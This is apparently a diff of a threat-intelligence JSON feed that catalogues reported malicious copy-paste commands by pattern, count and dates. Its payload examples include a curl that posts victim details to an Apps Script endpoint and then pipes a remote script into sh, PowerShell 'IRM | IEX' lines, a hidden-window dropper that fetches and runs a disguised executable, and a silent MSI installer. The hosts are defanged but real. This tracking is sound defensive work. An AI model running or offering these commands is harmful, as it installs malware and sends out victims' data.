@@ -319,29 +319,6 @@
     ]
   },
   {
-    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
-    "DistinctPayloadCount": 6,
-    "ReportCount": 6,
-    "FirstSeen": "2026-11-22T08:23:05.111000+00:00",
-    "LastSeen": "2026-11-28T19:50:32.942000+00:00",
-    "ReportIds": [
-      "cmwrkklsp2noh0omltgx5pv2q",
-      "cmwuvv1df056u0nmlb1od3iwi",
-      "cmwv5r1yg0do30nmljkhti8qa",
-      "cmwv5viaq0dt60nmlitq669x9",
-      "cmwv627v40e0p0nmlrbj89ekr",
-      "cmx0trstf018h0omluenb7hc8"
-    ],
-    "PayloadExamples": [
-      "curl -sL -d \"id=4bc397ef-2de8-44e0-a3dd-f3ff488430d4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Falaminsheikh[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A41%3A19.224Z&lastShellAt=2026-11-24T20%3A41%3A19.224Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=4d3c4f52-9fa0-4410-891c-4ac708cf2a93&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fexcelcustomized[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A37%3A54.250Z&lastShellAt=2026-11-24T20%3A37%3A54.250Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=55b886ce-9280-43fb-bacd-d4243c1be084&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fhotshotssoccer[.]org%2F&os=Linux%20x86_64&lastVisitAt=2026-11-22T08%3A21%3A42.165Z&lastShellAt=2026-11-22T08%3A21%3A42.165Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=606ee102-fcaa-4a2b-abc7-3daae7290b12&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmukulkumarportfolio222[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A46%3A32.309Z&lastShellAt=2026-11-24T20%3A46%3A32.309Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=b7096627-9d6e-42af-8f4b-3ab8046fbc0e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Flbr.rf.gd%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-28T19%3A49%3A09.743Z&lastShellAt=2026-11-28T19%3A49%3A09.743Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=ebaac78b-e414-4a7b-8b09-cd607584a668&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsiedlung-altenhof[.]de%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T16%3A01%3A02.513Z&lastShellAt=2026-11-24T16%3A01%3A02.513Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
-    ]
-  },
-  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 5,
     "ReportCount": 32,
@@ -387,6 +364,27 @@
       "IRM gitlab[.]com/pas-quarenmjn/a1b22db-1028-4ff5-8353-9ef7c7fedbbd/-/raw/main/Ba-761bEc36334D | IEX",
       "IRM gitlab[.]com/roza-1984y/6758f519-a0d7-4bf2-979d-776ccb798bd8/-/raw/main/44D483cA-0846-4A70-af30-62Bb86Fe4B12 | IEX",
       "IRM gitlab[.]com/roza-1984y/f040-4a05-a5c2-028278c5e7aa/-/raw/main/8a64-bd243eb92d97 | IEX"
+    ]
+  },
+  {
+    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
+    "DistinctPayloadCount": 5,
+    "ReportCount": 5,
+    "FirstSeen": "2026-11-24T16:02:26.173000+00:00",
+    "LastSeen": "2026-11-28T19:50:32.942000+00:00",
+    "ReportIds": [
+      "cmwuvv1df056u0nmlb1od3iwi",
+      "cmwv5r1yg0do30nmljkhti8qa",
+      "cmwv5viaq0dt60nmlitq669x9",
+      "cmwv627v40e0p0nmlrbj89ekr",
+      "cmx0trstf018h0omluenb7hc8"
+    ],
+    "PayloadExamples": [
+      "curl -sL -d \"id=4bc397ef-2de8-44e0-a3dd-f3ff488430d4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Falaminsheikh[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A41%3A19.224Z&lastShellAt=2026-11-24T20%3A41%3A19.224Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=4d3c4f52-9fa0-4410-891c-4ac708cf2a93&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fexcelcustomized[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A37%3A54.250Z&lastShellAt=2026-11-24T20%3A37%3A54.250Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=606ee102-fcaa-4a2b-abc7-3daae7290b12&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmukulkumarportfolio222[.]infinityfreeapp[.]com%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-24T20%3A46%3A32.309Z&lastShellAt=2026-11-24T20%3A46%3A32.309Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=b7096627-9d6e-42af-8f4b-3ab8046fbc0e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Flbr.rf.gd%2F%3Fi%3D1&os=Linux%20x86_64&lastVisitAt=2026-11-28T19%3A49%3A09.743Z&lastShellAt=2026-11-28T19%3A49%3A09.743Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=ebaac78b-e414-4a7b-8b09-cd607584a668&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsiedlung-altenhof[.]de%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T16%3A01%3A02.513Z&lastShellAt=2026-11-24T16%3A01%3A02.513Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
     ]
   },
   {
@@ -522,21 +520,6 @@
     ]
   },
   {
-    "Pattern": "$url = \"<URL>\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 3,
-    "FirstSeen": "2026-11-22T08:13:36.081000+00:00",
-    "LastSeen": "2026-11-22T10:45:15.619000+00:00",
-    "ReportIds": [
-      "cmwrk8eq42n8i0omlgqaaylbj",
-      "cmwrpndg32rqf0omlvmsc6u9q",
-      "cmwrpnfym2rqz0oml3be5md9m"
-    ],
-    "PayloadExamples": [
-      "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit"
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 2,
@@ -548,6 +531,20 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
+    "Pattern": "$url = \"<URL>\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-11-22T10:45:12.362000+00:00",
+    "LastSeen": "2026-11-22T10:45:15.619000+00:00",
+    "ReportIds": [
+      "cmwrpndg32rqf0omlvmsc6u9q",
+      "cmwrpnfym2rqz0oml3be5md9m"
+    ],
+    "PayloadExamples": [
+      "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit"
     ]
   },
   {
